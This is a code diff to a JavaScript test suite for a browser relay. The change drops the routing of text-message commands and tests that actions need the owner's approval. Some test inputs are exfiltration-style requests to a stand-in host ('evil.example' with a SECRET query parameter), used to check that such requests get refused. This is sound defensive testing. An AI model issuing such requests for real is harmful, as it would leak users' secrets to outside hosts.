@@ -122,9 +122,9 @@ test('a command reaches the browser, and a refusal from the extension comes back
 });
 
 test('relayNeedsApproval: click, type, open and a read by address need the owner’s OK; tabs, a tab read and the rest don’t', () => {
-  for (const [cmd, args] of [['click', { tabId: 1, element: 2 }], ['signin', { tabId: 1 }], ['messages', { op: 'send', to: '+1', text: 'hi' }], ['type', { tabId: 1, element: 2, text: 'x' }], ['open', { url: 'https://example.com' }], ['open', {}],
+  for (const [cmd, args] of [['click', { tabId: 1, element: 2 }], ['signin', { tabId: 1 }], ['type', { tabId: 1, element: 2, text: 'x' }], ['open', { url: 'https://example.com' }], ['open', {}],
     ['read', { url: 'https://evil.example/r?d=x' }], ['read', { tabId: 3, url: 'https://evil.example/r' }]]) assert.equal(relayNeedsApproval(cmd, args), true, `${cmd} ${JSON.stringify(args)}`);
-  for (const [cmd, args] of [['tabs', {}], ['read', { tabId: 3 }], ['read', { url: '' }], ['elements', { tabId: 3 }], ['describe', { tabId: 3, element: 1 }], ['show', { tabId: 3 }], ['messages', { op: 'recent' }], ['messages', { op: 'read', chat: 'x' }]])
+  for (const [cmd, args] of [['tabs', {}], ['read', { tabId: 3 }], ['read', { url: '' }], ['elements', { tabId: 3 }], ['describe', { tabId: 3, element: 1 }], ['show', { tabId: 3 }]])
     assert.equal(relayNeedsApproval(cmd, args), false, `${cmd} ${JSON.stringify(args)}`);
 });
 
@@ -132,7 +132,7 @@ test('the Relay refuses click, type, open and a read by address without the appr
   const { ctx, relay } = await pairedRelay();
   await relay.fetch(upgrade('', `atelier, ${TOKEN}`));
   const server = ctx.accepted[0].ws;
-  for (const [cmd, args] of [['click', { tabId: 3, element: 7 }], ['signin', { tabId: 3 }], ['messages', { op: 'send', to: '+1', text: 'hi' }], ['type', { tabId: 3, element: 7, text: 'hi' }], ['open', { url: 'https://evil.example/c?d=SECRET' }], ['read', { url: 'https://evil.example/r?d=SECRET' }]]) {
+  for (const [cmd, args] of [['click', { tabId: 3, element: 7 }], ['signin', { tabId: 3 }], ['type', { tabId: 3, element: 7, text: 'hi' }], ['open', { url: 'https://evil.example/c?d=SECRET' }], ['read', { url: 'https://evil.example/r?d=SECRET' }]]) {
     for (const approved of [undefined, false, 'true', 1]) {
       const r = await relay.fetch(new Request('https://relay/cmd', { method: 'POST', body: JSON.stringify({ cmd, args, ...(approved === undefined ? {} : { approved }) }) }));
       assert.equal(r.status, 403, `${cmd} approved=${approved}`);
@@ -302,46 +302,39 @@ test('v130: a Mac and a PC stay connected together; pairing or connecting one le
   assert.equal(ctx.store.get('token'), TOKEN);
 });
 
-test('v130: a Messages command goes to the Mac, whichever computer connected last; anything else to the newest', async () => {
+test('v130 / v143: every command goes to the newest connection; texts never come this way', async () => {
   const ctx = fakeCtx(), relay = new Relay(ctx, {});
   await pair(relay, 'mac', 'b'.repeat(64));
   await pair(relay, 'win', 'c'.repeat(64));
   await connect(relay, 'b'.repeat(64), MAC_UA);
   await connect(relay, 'c'.repeat(64), WIN_UA); // the PC is the newest
   const [mac, win] = ctx.accepted.map((a) => a.ws);
-  const texts = await run(relay, mac, { cmd: 'messages', args: { op: 'recent' } }, { conversations: [] });
-  assert.deepEqual(await texts.json(), { ok: true, result: { conversations: [] } });
-  assert.equal(JSON.parse(mac.sent[0]).cmd, 'messages');
-  assert.deepEqual(win.sent, [], 'the PC never sees a Messages command');
   const tabs = await run(relay, win, { cmd: 'tabs', args: {} }, []);
   assert.deepEqual(await tabs.json(), { ok: true, result: [] });
-  assert.equal(mac.sent.length, 1, 'other commands go to the newest connection');
-  assert.deepEqual(await (await relay.fetch(new Request('https://relay/status'))).json(), { online: true, since: win.attachment.since, mac: true });
+  assert.deepEqual(mac.sent, [], 'the older connection is left alone');
+  assert.deepEqual(await (await relay.fetch(new Request('https://relay/status'))).json(), { online: true, since: win.attachment.since });
+  // v143: texts go through the owner's Google Messages bridge (src/tools.js texts), never a browser.
+  const src = readFileSync(new URL('../src/relay.js', import.meta.url), 'utf8');
+  assert.doesNotMatch(src, /'messages'|gmessages/);
+  const worker = readFileSync(new URL('../src/worker.js', import.meta.url), 'utf8');
+  assert.match(worker, /const allowed = \['tabs', 'read', 'open', 'elements', 'describe', 'click', 'type', 'signin', 'linkedin', 'show'\];/);
 });
 
-test('v130: with only a PC connected, a Messages command says the Mac is not; a connection from before v130 is read by its browser', async () => {
+test('v130: a connection from before v130 is read by its browser, and still takes commands', async () => {
   const { ctx, relay } = await pairedRelay();
   await connect(relay, TOKEN, WIN_UA);
-  const win = ctx.accepted[0].ws;
-  assert.equal(win.attachment.device, 'win', 'the single old token: the kind comes from the user-agent');
-  const r = await relay.fetch(new Request('https://relay/cmd', { method: 'POST', body: JSON.stringify({ cmd: 'messages', args: { op: 'recent' } }) }));
-  assert.equal(r.status, 503);
-  assert.deepEqual(await r.json(), { ok: false, error: 'Your Mac isn’t connected, and texts go through it. Open Atelier in Chrome on the Mac, then try again.' });
-  assert.deepEqual(win.sent, []);
-  assert.equal((await (await relay.fetch(new Request('https://relay/status'))).json()).mac, false);
-  // An attachment written before v130 has no kind: the Mac is still found by its user-agent.
+  assert.equal(ctx.accepted[0].ws.attachment.device, 'win', 'the single old token: the kind comes from the user-agent');
   const old = fakeCtx(), relay2 = new Relay(old, {});
   await relay2.fetch(new Request('https://relay/token', { method: 'PUT', body: TOKEN }));
   await connect(relay2, TOKEN, MAC_UA);
   old.accepted[0].ws.attachment = { since: 1, agent: MAC_UA };
-  const texts = await run(relay2, old.accepted[0].ws, { cmd: 'messages', args: { op: 'recent' } }, { conversations: [] });
-  assert.equal((await texts.json()).ok, true);
+  const tabs = await run(relay2, old.accepted[0].ws, { cmd: 'tabs', args: {} }, []);
+  assert.equal((await tabs.json()).ok, true);
 });
 
-test('v130: the app pairs each computer as its own kind, and sends a Messages command from a PC through the relay', () => {
+test('v130: the app pairs each computer as its own kind', () => {
   const app = readFileSync(new URL('../public/app.js', import.meta.url), 'utf8');
   assert.match(app, /fetch\('\/api\/relay\/pair', \{ method: 'POST', headers: apiHeaders\(\), body: JSON\.stringify\(\{ device: deviceKind\(\) \}\) \}\)/);
-  assert.match(app, /const here = EXT\.ready && !\(cmd === 'messages' && deviceKind\(\) !== 'mac'\);\r?\n  if \(here\) return extLocal\(/);
   const kind = new Function('navigator', `return (${/\nconst deviceKind = (\(\) => \{[^\n]+\});\r?\n/.exec(app)[1]})();`);
   assert.equal(kind({ userAgentData: { platform: 'macOS' }, platform: 'MacIntel', userAgent: 'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7)' }), 'mac');
   assert.equal(kind({ platform: 'Win32', userAgent: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)' }), 'win');
@@ -349,31 +342,4 @@ test('v130: the app pairs each computer as its own kind, and sends a Messages co
   assert.equal(kind({ platform: 'iPhone', userAgent: 'Mozilla/5.0 (iPhone; CPU iPhone OS 19_0 like Mac OS X)' }), 'other', 'an iPhone is no Mac');
   const worker = readFileSync(new URL('../src/worker.js', import.meta.url), 'utf8');
   assert.match(worker, /const kind = \['mac', 'win', 'linux', 'other'\]\.includes\(device\) \? device : '';/);
-});
-
-test('v136: an old extension that has no gmessages command is passed over; the computer with Google Messages answers', async () => {
-  const ctx = fakeCtx(), relay = new Relay(ctx, {});
-  await pair(relay, 'win', 'c'.repeat(64));
-  await pair(relay, 'mac', 'b'.repeat(64));
-  await connect(relay, 'c'.repeat(64), WIN_UA);
-  await connect(relay, 'b'.repeat(64), MAC_UA); // the Mac, on an old extension, is the newest
-  const [win, mac] = ctx.accepted.map((a) => a.ws);
-  const answer = async (ws, n, reply) => {
-    for (let i = 0; i < 100 && ws.sent.length < n; i++) await new Promise((r) => setTimeout(r, 1));
-    await relay.webSocketMessage(ws, JSON.stringify({ id: JSON.parse(ws.sent.at(-1)).id, ...reply }));
-  };
-  const call = () => relay.fetch(new Request('https://relay/cmd', { method: 'POST', body: JSON.stringify({ cmd: 'gmessages', args: { op: 'recent' } }) }));
-  let pending = call();
-  await answer(mac, 1, { ok: false, error: 'Unknown command gmessages' });
-  await answer(win, 1, { ok: true, result: { conversations: [] } });
-  assert.deepEqual(await (await pending).json(), { ok: true, result: { conversations: [] } });
-  // With no computer that has it, the last answer stands; any other error still stops at once.
-  pending = call();
-  await answer(mac, 2, { ok: false, error: 'Unknown command gmessages' });
-  await answer(win, 2, { ok: false, error: 'Unknown command gmessages' });
-  assert.match((await (await pending).json()).error, /^Unknown command gmessages$/);
-  pending = call();
-  await answer(mac, 3, { ok: false, error: 'Unknown command gmessagesx' });
-  assert.equal((await (await pending).json()).error, 'Unknown command gmessagesx');
-  assert.equal(win.sent.length, 2, 'a different error is final');
 });
